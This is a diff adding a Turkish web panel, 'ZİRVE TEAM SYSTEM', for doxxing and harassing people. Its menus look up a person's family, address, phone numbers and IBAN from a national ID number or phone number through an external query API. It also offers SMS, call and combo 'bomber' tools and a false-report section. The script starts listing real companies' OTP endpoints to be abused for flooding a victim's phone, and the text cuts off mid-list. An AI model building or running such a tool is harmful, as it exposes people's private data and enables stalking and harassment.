@@ -1,0 +1,2377 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ZİRVE TEAM</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+            user-select: none;
+        }
+
+        body {
+            background: #000;
+            color: #fff;
+            min-height: 100vh;
+            overflow-x: hidden;
+            background-image: url('https://i.ibb.co/xqdvK82h/MG-20251206-051036-943.jpg');
+            background-size: cover;
+            background-attachment: fixed;
+            background-position: center;
+        }
+
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.85);
+            z-index: -1;
+        }
+
+        .container {
+            max-width: 1600px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        /* SİDEBAR MENÜ */
+        .sidebar {
+            position: fixed;
+            left: -400px;
+            top: 0;
+            width: 400px;
+            height: 100vh;
+            background: rgba(20, 20, 20, 0.98);
+            border-right: 3px solid #fff;
+            padding: 40px 30px;
+            z-index: 1000;
+            transition: left 0.4s ease;
+            overflow-y: auto;
+            box-shadow: 5px 0 40px rgba(255, 255, 255, 0.1);
+        }
+
+        .sidebar.active {
+            left: 0;
+        }
+
+        /* PROFİL KISMI - SİYAH BEYAZ */
+        .sidebar-header {
+            text-align: center;
+            margin-bottom: 50px;
+            padding-bottom: 30px;
+            border-bottom: 2px solid #fff;
+        }
+
+        .profile-image {
+            width: 140px;
+            height: 140px;
+            border-radius: 50%;
+            border: 3px solid #fff;
+            margin: 0 auto 25px;
+            background: url('https://i.ibb.co/xqdvK82h/MG-20251206-051036-943.jpg') center/cover;
+            box-shadow: 0 0 20px rgba(255, 255, 255, 0.2);
+        }
+
+        .profile-title {
+            color: #fff;
+            font-size: 24px;
+            margin-bottom: 10px;
+            font-weight: bold;
+            letter-spacing: 2px;
+        }
+
+        .system-name {
+            color: #fff;
+            font-size: 32px;
+            margin-bottom: 15px;
+            font-weight: bold;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            border-bottom: 2px solid #fff;
+            padding-bottom: 10px;
+        }
+
+        .motto {
+            color: #fff;
+            font-size: 18px;
+            line-height: 1.6;
+            margin-top: 20px;
+            font-weight: bold;
+            letter-spacing: 1px;
+        }
+
+        /* MENÜ BUTONLARI - SİYAH BEYAZ */
+        .menu-section {
+            margin-bottom: 35px;
+        }
+
+        .menu-title {
+            color: #fff;
+            font-size: 22px;
+            margin-bottom: 25px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid #fff;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            font-weight: bold;
+        }
+
+        .menu-btn {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 15px;
+            padding: 25px 30px;
+            color: #fff;
+            font-size: 20px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .menu-btn:hover {
+            background: rgba(255, 255, 255, 0.15);
+            border-color: #fff;
+            transform: translateX(10px);
+            box-shadow: 0 5px 20px rgba(255, 255, 255, 0.2);
+        }
+
+        .menu-btn.active {
+            background: rgba(255, 255, 255, 0.25);
+            border-color: #fff;
+            box-shadow: 0 0 25px rgba(255, 255, 255, 0.3);
+        }
+
+        .btn-icon {
+            color: #fff;
+            font-size: 28px;
+            width: 60px;
+            height: 60px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 12px;
+            border: 2px solid rgba(255, 255, 255, 0.3);
+        }
+
+        .btn-text {
+            flex: 1;
+            margin-left: 20px;
+        }
+
+        .btn-arrow {
+            color: #fff;
+            font-size: 22px;
+            transition: transform 0.3s ease;
+        }
+
+        .menu-btn.active .btn-arrow {
+            transform: rotate(90deg);
+        }
+
+        /* SORGULA BUTONLARI - SİYAH BEYAZ */
+        .submenu {
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.5s ease;
+            background: rgba(0, 0, 0, 0.5);
+            border-radius: 12px;
+            margin-bottom: 20px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .submenu.active {
+            max-height: 600px;
+            padding: 20px;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+
+        .query-btn {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid rgba(255, 255, 255, 0.2);
+            border-radius: 12px;
+            padding: 20px 25px;
+            color: #fff;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-bottom: 15px;
+            text-align: left;
+        }
+
+        .query-btn:hover {
+            background: rgba(255, 255, 255, 0.15);
+            border-color: #fff;
+            transform: translateX(10px);
+            box-shadow: 0 5px 15px rgba(255, 255, 255, 0.2);
+        }
+
+        .query-btn.active {
+            background: rgba(255, 255, 255, 0.25);
+            border-color: #fff;
+            box-shadow: 0 0 20px rgba(255, 255, 255, 0.3);
+        }
+
+        .query-icon {
+            color: #fff;
+            font-size: 24px;
+            width: 50px;
+            height: 50px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 10px;
+            border: 1px solid rgba(255, 255, 255, 0.3);
+        }
+
+        .query-text {
+            flex: 1;
+            margin-left: 20px;
+        }
+
+        .query-badge {
+            background: #fff;
+            color: #000;
+            font-size: 13px;
+            padding: 6px 15px;
+            border-radius: 20px;
+            font-weight: bold;
+            box-shadow: 0 0 10px rgba(255, 255, 255, 0.5);
+        }
+
+        /* MENÜ TOGGLE BUTTON */
+        .menu-toggle {
+            position: fixed;
+            top: 35px;
+            left: 35px;
+            background: #fff;
+            color: #000;
+            border: none;
+            width: 70px;
+            height: 70px;
+            border-radius: 20px;
+            font-size: 32px;
+            cursor: pointer;
+            z-index: 999;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 5px 20px rgba(255, 255, 255, 0.3);
+            transition: all 0.3s ease;
+        }
+
+        .menu-toggle:hover {
+            background: #f0f0f0;
+            transform: scale(1.1);
+            box-shadow: 0 8px 25px rgba(255, 255, 255, 0.4);
+        }
+
+        /* ANA İÇERİK */
+        .main-content {
+            margin-left: 0;
+            transition: margin-left 0.4s ease;
+            padding: 30px;
+        }
+
+        .main-content.sidebar-open {
+            margin-left: 400px;
+        }
+
+        /* WELCOME SECTION - SİYAH BEYAZ */
+        .welcome-section {
+            max-width: 1200px;
+            margin: 120px auto;
+            text-align: center;
+            background: rgba(20, 20, 20, 0.9);
+            padding: 70px 50px;
+            border-radius: 30px;
+            border: 3px solid #fff;
+            box-shadow: 0 10px 40px rgba(255, 255, 255, 0.1);
+        }
+
+        .welcome-logo {
+            width: 220px;
+            height: 220px;
+            border-radius: 50%;
+            border: 4px solid #fff;
+            margin: 0 auto 50px;
+            background: url('https://i.ibb.co/xqdvK82h/MG-20251206-051036-943.jpg') center/cover;
+            box-shadow: 0 0 30px rgba(255, 255, 255, 0.3);
+        }
+
+        .welcome-title {
+            font-size: 48px;
+            color: #fff;
+            margin-bottom: 20px;
+            font-weight: bold;
+            letter-spacing: 3px;
+            text-transform: uppercase;
+        }
+
+        .welcome-subtitle {
+            font-size: 28px;
+            color: #fff;
+            margin-bottom: 40px;
+            line-height: 1.6;
+            font-weight: bold;
+            letter-spacing: 2px;
+            border-bottom: 2px solid #fff;
+            padding-bottom: 20px;
+        }
+
+        /* STATS GRID - SİYAH BEYAZ */
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 40px;
+            margin: 60px auto;
+            max-width: 1200px;
+        }
+
+        .stat-card {
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 20px;
+            padding: 40px 30px;
+            text-align: center;
+            transition: all 0.3s ease;
+        }
+
+        .stat-card:hover {
+            transform: translateY(-10px);
+            border-color: #fff;
+            box-shadow: 0 15px 30px rgba(255, 255, 255, 0.2);
+            background: rgba(255, 255, 255, 0.1);
+        }
+
+        .stat-icon {
+            font-size: 50px;
+            color: #fff;
+            margin-bottom: 30px;
+        }
+
+        .stat-number {
+            font-size: 48px;
+            font-weight: bold;
+            color: #fff;
+            margin-bottom: 15px;
+        }
+
+        .stat-label {
+            font-size: 18px;
+            color: #fff;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+        }
+
+        /* QUERY CONTENT */
+        .query-container {
+            display: none;
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .query-container.active {
+            display: block;
+        }
+
+        /* BOMBER STYLES */
+        .bomber-section {
+            max-width: 800px;
+            margin: 0 auto;
+        }
+
+        .bomber-title {
+            font-size: 36px;
+            color: #fff;
+            text-align: center;
+            margin-bottom: 40px;
+            padding-bottom: 20px;
+            border-bottom: 3px solid #fff;
+            letter-spacing: 2px;
+            font-weight: bold;
+        }
+
+        .bomber-form {
+            background: rgba(255, 255, 255, 0.05);
+            padding: 40px;
+            border-radius: 20px;
+            border: 2px solid rgba(255, 255, 255, 0.2);
+            box-shadow: 0 10px 30px rgba(255, 255, 255, 0.1);
+            margin-bottom: 30px;
+        }
+
+        .form-group {
+            margin-bottom: 30px;
+        }
+
+        .form-group label {
+            display: block;
+            color: #fff;
+            margin-bottom: 15px;
+            font-size: 20px;
+            font-weight: bold;
+            letter-spacing: 1px;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 18px;
+            background: rgba(0, 0, 0, 0.7);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 10px;
+            color: #fff;
+            font-size: 18px;
+            transition: all 0.3s ease;
+        }
+
+        .form-control:focus {
+            outline: none;
+            border-color: #fff;
+            box-shadow: 0 0 20px rgba(255, 255, 255, 0.3);
+            background: rgba(0, 0, 0, 0.8);
+        }
+
+        .bomber-options {
+            display: flex;
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+
+        .option-btn {
+            flex: 1;
+            padding: 20px;
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 15px;
+            color: #fff;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-align: center;
+        }
+
+        .option-btn.active {
+            background: rgba(255, 255, 255, 0.2);
+            border-color: #fff;
+            box-shadow: 0 0 20px rgba(255, 255, 255, 0.3);
+        }
+
+        .option-btn:hover {
+            background: rgba(255, 255, 255, 0.15);
+            border-color: #fff;
+        }
+
+        .submit-btn {
+            background: #fff;
+            color: #000;
+            border: none;
+            padding: 22px 45px;
+            border-radius: 15px;
+            font-size: 20px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 15px;
+            margin: 50px auto 0;
+            width: 300px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            box-shadow: 0 10px 25px rgba(255, 255, 255, 0.2);
+        }
+
+        .submit-btn:hover {
+            background: #f0f0f0;
+            transform: translateY(-5px);
+            box-shadow: 0 15px 30px rgba(255, 255, 255, 0.3);
+        }
+
+        .submit-btn.stop {
+            background: #ff4444;
+            color: #fff;
+        }
+
+        .submit-btn.stop:hover {
+            background: #ff3333;
+        }
+
+        /* RESULTS - SİYAH BEYAZ */
+        .result-box {
+            background: rgba(0, 0, 0, 0.8);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 15px;
+            padding: 30px;
+            margin-top: 40px;
+            max-height: 500px;
+            overflow-y: auto;
+            display: none;
+        }
+
+        .result-box.active {
+            display: block;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .result-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 25px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid rgba(255, 255, 255, 0.3);
+        }
+
+        .result-title {
+            color: #fff;
+            font-size: 24px;
+            font-weight: bold;
+            letter-spacing: 1px;
+        }
+
+        .result-content {
+            color: #fff;
+            font-family: 'Courier New', monospace;
+            white-space: pre-wrap;
+            font-size: 14px;
+            line-height: 1.6;
+            background: rgba(0, 0, 0, 0.5);
+            padding: 20px;
+            border-radius: 10px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        /* LOGS */
+        .log-entry {
+            padding: 12px;
+            margin: 8px 0;
+            border-radius: 8px;
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            font-family: 'Courier New', monospace;
+            font-size: 13px;
+            border-left: 4px solid #666;
+        }
+
+        .log-success {
+            color: #4CAF50;
+            border-left-color: #4CAF50;
+        }
+
+        .log-failed {
+            color: #f44336;
+            border-left-color: #f44336;
+        }
+
+        .log-info {
+            color: #2196F3;
+            border-left-color: #2196F3;
+        }
+
+        .log-warning {
+            color: #FF9800;
+            border-left-color: #FF9800;
+        }
+
+        /* CONTROL BUTTONS */
+        .control-buttons {
+            display: flex;
+            gap: 15px;
+            justify-content: center;
+            margin-top: 20px;
+        }
+
+        .control-btn {
+            padding: 12px 25px;
+            background: rgba(255, 255, 255, 0.1);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 10px;
+            color: #fff;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .control-btn:hover {
+            background: rgba(255, 255, 255, 0.2);
+            border-color: #fff;
+        }
+
+        .control-btn.start {
+            background: #4CAF50;
+            border-color: #4CAF50;
+        }
+
+        .control-btn.stop {
+            background: #f44336;
+            border-color: #f44336;
+        }
+
+        .control-btn.pause {
+            background: #FF9800;
+            border-color: #FF9800;
+        }
+
+        /* DURUM GÖSTERGESİ */
+        .status-indicator {
+            display: inline-block;
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            margin-right: 10px;
+        }
+
+        .status-active {
+            background: #4CAF50;
+            box-shadow: 0 0 10px #4CAF50;
+        }
+
+        .status-paused {
+            background: #FF9800;
+            box-shadow: 0 0 10px #FF9800;
+        }
+
+        .status-stopped {
+            background: #f44336;
+            box-shadow: 0 0 10px #f44336;
+        }
+
+        /* FOOTER */
+        .footer {
+            text-align: center;
+            margin-top: 80px;
+            padding-top: 30px;
+            border-top: 2px solid #fff;
+            color: #fff;
+            font-size: 16px;
+        }
+
+        .copyright {
+            color: #fff;
+            margin-top: 20px;
+            font-size: 20px;
+            font-weight: bold;
+            letter-spacing: 2px;
+        }
+
+        /* RESPONSIVE */
+        @media (max-width: 1200px) {
+            .sidebar {
+                width: 350px;
+                left: -350px;
+            }
+            
+            .main-content.sidebar-open {
+                margin-left: 350px;
+            }
+            
+            .stats-grid {
+                grid-template-columns: repeat(2, 1fr);
+                max-width: 800px;
+            }
+        }
+
+        @media (max-width: 768px) {
+            .sidebar {
+                width: 280px;
+                left: -280px;
+            }
+            
+            .main-content.sidebar-open {
+                margin-left: 0;
+            }
+            
+            .menu-toggle {
+                top: 25px;
+                left: 25px;
+                width: 60px;
+                height: 60px;
+                font-size: 24px;
+            }
+            
+            .welcome-section {
+                padding: 40px 30px;
+                margin: 80px auto;
+            }
+            
+            .welcome-title {
+                font-size: 36px;
+            }
+            
+            .welcome-subtitle {
+                font-size: 22px;
+            }
+            
+            .stats-grid {
+                grid-template-columns: 1fr;
+                gap: 25px;
+            }
+            
+            .stat-card {
+                padding: 30px 20px;
+            }
+            
+            .stat-number {
+                font-size: 42px;
+            }
+            
+            .bomber-title {
+                font-size: 28px;
+            }
+            
+            .bomber-form {
+                padding: 25px;
+            }
+            
+            .bomber-options {
+                flex-direction: column;
+            }
+            
+            .submit-btn {
+                width: 100%;
+                max-width: 300px;
+            }
+        }
+
+        /* SCROLLBAR */
+        ::-webkit-scrollbar {
+            width: 10px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 10px;
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: #fff;
+            border-radius: 10px;
+        }
+
+        /* LOADING */
+        .loading {
+            display: inline-block;
+            width: 25px;
+            height: 25px;
+            border: 4px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s linear infinite;
+            margin-right: 15px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* ÇOKLU NUMARA GİRİŞİ */
+        .multi-input {
+            display: flex;
+            gap: 10px;
+        }
+
+        .multi-input input {
+            flex: 1;
+        }
+
+        .add-btn {
+            background: rgba(255, 255, 255, 0.1);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 10px;
+            color: #fff;
+            padding: 0 20px;
+            cursor: pointer;
+            font-size: 24px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s ease;
+        }
+
+        .add-btn:hover {
+            background: rgba(255, 255, 255, 0.2);
+            border-color: #fff;
+        }
+
+        .phone-list {
+            margin-top: 15px;
+            max-height: 200px;
+            overflow-y: auto;
+            background: rgba(0, 0, 0, 0.5);
+            border-radius: 10px;
+            padding: 15px;
+        }
+
+        .phone-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 10px;
+            margin: 5px 0;
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 8px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .remove-phone {
+            color: #ff4444;
+            cursor: pointer;
+            font-size: 18px;
+            padding: 5px 10px;
+        }
+
+        .remove-phone:hover {
+            color: #ff0000;
+        }
+    </style>
+</head>
+<body>
+    <div class="overlay"></div>
+    
+    <!-- MENÜ TOGGLE BUTTON -->
+    <button class="menu-toggle" id="menuToggle">
+        <i class="fas fa-bars"></i>
+    </button>
+    
+    <!-- SİDEBAR MENÜ -->
+    <div class="sidebar" id="sidebar">
+        <div class="sidebar-header">
+            <div class="profile-image"></div>
+            <div class="profile-title">PROFİL</div>
+            <div class="system-name">ZİRVE TEAM SYSTEM</div>
+            <div class="motto">SEN BİZİ BULAMASSIN<br>BİZ SENİ BULURUZ</div>
+        </div>
+        
+        <!-- AİLE SORGULARI -->
+        <div class="menu-section">
+            <div class="menu-title">AİLE SORGULARI</div>
+            <div class="menu-btn" data-category="aile">
+                <div class="btn-icon">
+                    <i class="fas fa-users"></i>
+                </div>
+                <div class="btn-text">Aile Sorguları</div>
+                <div class="btn-arrow">
+                    <i class="fas fa-chevron-right"></i>
+                </div>
+            </div>
+            <div class="submenu" id="aile-submenu">
+                <div class="query-btn" data-query="aile">
+                    <div class="query-icon">
+                        <i class="fas fa-user-friends"></i>
+                    </div>
+                    <div class="query-text">Aile Bilgileri</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="soyagaci">
+                    <div class="query-icon">
+                        <i class="fas fa-sitemap"></i>
+                    </div>
+                    <div class="query-text">Soy Ağacı</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="sulale">
+                    <div class="query-icon">
+                        <i class="fas fa-network-wired"></i>
+                    </div>
+                    <div class="query-text">Sülale</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="es">
+                    <div class="query-icon">
+                        <i class="fas fa-heart"></i>
+                    </div>
+                    <div class="query-text">Eş Bilgisi</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- TC SORGULARI -->
+        <div class="menu-section">
+            <div class="menu-title">TC SORGULARI</div>
+            <div class="menu-btn" data-category="tc">
+                <div class="btn-icon">
+                    <i class="fas fa-id-card"></i>
+                </div>
+                <div class="btn-text">TC Sorguları</div>
+                <div class="btn-arrow">
+                    <i class="fas fa-chevron-right"></i>
+                </div>
+            </div>
+            <div class="submenu" id="tc-submenu">
+                <div class="query-btn" data-query="tumiletisim">
+                    <div class="query-icon">
+                        <i class="fas fa-phone"></i>
+                    </div>
+                    <div class="query-text">Tüm İletişim</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="adresvegsm">
+                    <div class="query-icon">
+                        <i class="fas fa-map-marker-alt"></i>
+                    </div>
+                    <div class="query-text">Adres & GSM</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="tcvegsm">
+                    <div class="query-icon">
+                        <i class="fas fa-mobile-alt"></i>
+                    </div>
+                    <div class="query-text">TC & GSM</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="profil">
+                    <div class="query-icon">
+                        <i class="fas fa-user"></i>
+                    </div>
+                    <div class="query-text">Profil</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="tcgsm">
+                    <div class="query-icon">
+                        <i class="fas fa-address-card"></i>
+                    </div>
+                    <div class="query-text">TC GSM</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- AD SOYAD SORGULARI -->
+        <div class="menu-section">
+            <div class="menu-title">AD SOYAD SORGULARI</div>
+            <div class="menu-btn" data-category="adsoyad">
+                <div class="btn-icon">
+                    <i class="fas fa-user-friends"></i>
+                </div>
+                <div class="btn-text">Ad Soyad Sorguları</div>
+                <div class="btn-arrow">
+                    <i class="fas fa-chevron-right"></i>
+                </div>
+            </div>
+            <div class="submenu" id="adsoyad-submenu">
+                <div class="query-btn" data-query="adsoyadpro">
+                    <div class="query-icon">
+                        <i class="fas fa-user-tie"></i>
+                    </div>
+                    <div class="query-text">Ad Soyad Pro</div>
+                    <div class="query-badge">PRO</div>
+                </div>
+                <div class="query-btn" data-query="adsoyad">
+                    <div class="query-icon">
+                        <i class="fas fa-user"></i>
+                    </div>
+                    <div class="query-text">Ad Soyad</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- GSM SORGULARI -->
+        <div class="menu-section">
+            <div class="menu-title">GSM SORGULARI</div>
+            <div class="menu-btn" data-category="gsm">
+                <div class="btn-icon">
+                    <i class="fas fa-mobile-alt"></i>
+                </div>
+                <div class="btn-text">GSM Sorguları</div>
+                <div class="btn-arrow">
+                    <i class="fas fa-chevron-right"></i>
+                </div>
+            </div>
+            <div class="submenu" id="gsm-submenu">
+                <div class="query-btn" data-query="operator">
+                    <div class="query-icon">
+                        <i class="fas fa-sim-card"></i>
+                    </div>
+                    <div class="query-text">Operatör Sorgu</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="gsmtc">
+                    <div class="query-icon">
+                        <i class="fas fa-phone-alt"></i>
+                    </div>
+                    <div class="query-text">GSM'den TC</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- DİĞER SORGULAR -->
+        <div class="menu-section">
+            <div class="menu-title">DİĞER SORGULAR</div>
+            <div class="menu-btn" data-category="diger">
+                <div class="btn-icon">
+                    <i class="fas fa-cogs"></i>
+                </div>
+                <div class="btn-text">Diğer Sorgular</div>
+                <div class="btn-arrow">
+                    <i class="fas fa-chevron-right"></i>
+                </div>
+            </div>
+            <div class="submenu" id="diger-submenu">
+                <div class="query-btn" data-query="iban">
+                    <div class="query-icon">
+                        <i class="fas fa-university"></i>
+                    </div>
+                    <div class="query-text">IBAN Sorgu</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+                <div class="query-btn" data-query="log">
+                    <div class="query-icon">
+                        <i class="fas fa-globe"></i>
+                    </div>
+                    <div class="query-text">Site Log Sorgu</div>
+                    <div class="query-badge">FREE</div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- BOMBER SİSTEMİ -->
+        <div class="menu-section">
+            <div class="menu-title">BOMBER SİSTEMİ</div>
+            <div class="menu-btn" data-category="bomber">
+                <div class="btn-icon">
+                    <i class="fas fa-bomb"></i>
+                </div>
+                <div class="btn-text">Bomber Sistem</div>
+                <div class="btn-arrow">
+                    <i class="fas fa-chevron-right"></i>
+                </div>
+            </div>
+            <div class="submenu" id="bomber-submenu">
+                <div class="query-btn" data-query="sms-bomber">
+                    <div class="query-icon">
+                        <i class="fas fa-comment-alt"></i>
+                    </div>
+                    <div class="query-text">SMS Bomber</div>
+                    <div class="query-badge">POWER</div>
+                </div>
+                <div class="query-btn" data-query="call-bomber">
+                    <div class="query-icon">
+                        <i class="fas fa-phone-alt"></i>
+                    </div>
+                    <div class="query-text">Arama Bomber</div>
+                    <div class="query-badge">ULTRA</div>
+                </div>
+                <div class="query-btn" data-query="combo-bomber">
+                    <div class="query-icon">
+                        <i class="fas fa-layer-group"></i>
+                    </div>
+                    <div class="query-text">Combo Bomber</div>
+                    <div class="query-badge">MEGA</div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- İHBAR SİSTEMİ -->
+        <div class="menu-section">
+            <div class="menu-title">İHBAR SİSTEMİ</div>
+            <div class="menu-btn" data-category="ihbar">
+                <div class="btn-icon">
+                    <i class="fas fa-exclamation-triangle"></i>
+                </div>
+                <div class="btn-text">İhbar Sistemi</div>
+                <div class="btn-arrow">
+                    <i class="fas fa-chevron-right"></i>
+                </div>
+            </div>
+            <div class="submenu" id="ihbar-submenu">
+                <div class="query-btn" data-query="jandarma-ihbar">
+                    <div class="query-icon">
+                        <i class="fas fa-shield-alt"></i>
+                    </div>
+                    <div class="query-text">Jandarma İhbar</div>
+                    <div class="query-badge">HOT</div>
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <!-- ANA İÇERİK -->
+    <div class="main-content" id="mainContent">
+        <!-- GİRİŞ EKRANI -->
+        <div id="welcome-screen">
+            <div class="welcome-section">
+                <div class="welcome-logo"></div>
+                <h1 class="welcome-title">ZİRVE TEAM SYSTEM</h1>
+                <p class="welcome-subtitle">SEN BİZİ BULAMASSIN<br>BİZ SENİ BULURUZ</p>
+                
+                <div class="stats-grid">
+                    <div class="stat-card">
+                        <div class="stat-icon">
+                            <i class="fas fa-users"></i>
+                        </div>
+                        <div class="stat-number" id="activeUsers">1,784</div>
+                        <div class="stat-label">Aktif Kullanıcı</div>
+                    </div>
+                    
+                    <div class="stat-card">
+                        <div class="stat-icon">
+                            <i class="fas fa-bolt"></i>
+                        </div>
+                        <div class="stat-number" id="activeApis">23</div>
+                        <div class="stat-label">Aktif Sistem</div>
+                    </div>
+                    
+                    <div class="stat-card">
+                        <div class="stat-icon">
+                            <i class="fas fa-search"></i>
+                        </div>
+                        <div class="stat-number" id="totalQueries">23,921</div>
+                        <div class="stat-label">Toplam Sorgu</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- BOMBER EKRANI -->
+        <div id="query-screens" style="display: none;"></div>
+        
+        <!-- FOOTER -->
+        <div class="footer">
+            <p>© 2024 ZİRVE TEAM - Tüm hakları saklıdır.</p>
+            <p class="copyright">ZİRVE TEAM SYSTEM</p>
+        </div>
+    </div>
+
+    <script>
+        // API Endpoint'leri
+        const apiEndpoints = {
+            'log': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/log?site=',
+            'iban': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/iban?iban=',
+            'tumiletisim': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/tumiletisim?tc=',
+            'adresvegsm': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/adresvegsm?tc=',
+            'tcvegsm': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/tcvegsm?tc=',
+            'profil': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/profil?tc=',
+            'adsoyadpro': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/adsoyadpro?ad=',
+            'adsoyad': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/adsoyad?ad=',
+            'tcgsm': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/tcgsm?tc=',
+            'operator': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/operator?numara=',
+            'gsmtc': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/gsmtc?gsm=',
+            'soyagaci': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/soyagaci?tc=',
+            'sulale': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/sulale?tc=',
+            'es': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/es?tc=',
+            'aile': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/aile?tc=',
+            'yas': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/yas?tc=',
+            'tc2': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/tc2?tc=',
+            'adres': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/adres?tc=',
+            'haneadres': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/haneadres?tc=',
+            'ailebuyuklugu': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/ailebuyuklugu?tc=',
+            'sulaledenteyzesorgu': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/sulaledenteyzesorgu?tc=',
+            'sulaledenhalasorgu': 'https://api.nabisystem.sorgu.tr.org.totalh.net/api/sulaledenhalasorgu?tc='
+        };
+
+        // SMS Bomber API Listesi
+        const smsApis = [
+            {
+                name: "Filemarket",
+                url: "https://api.filemarket.com.tr/v1/otp/send",
+                method: "POST",
+                data: (phone) => ({ mobilePhoneNumber: `90${phone}` }),
+                check: (response) => response.data === "200 OK"
+            },
+            {
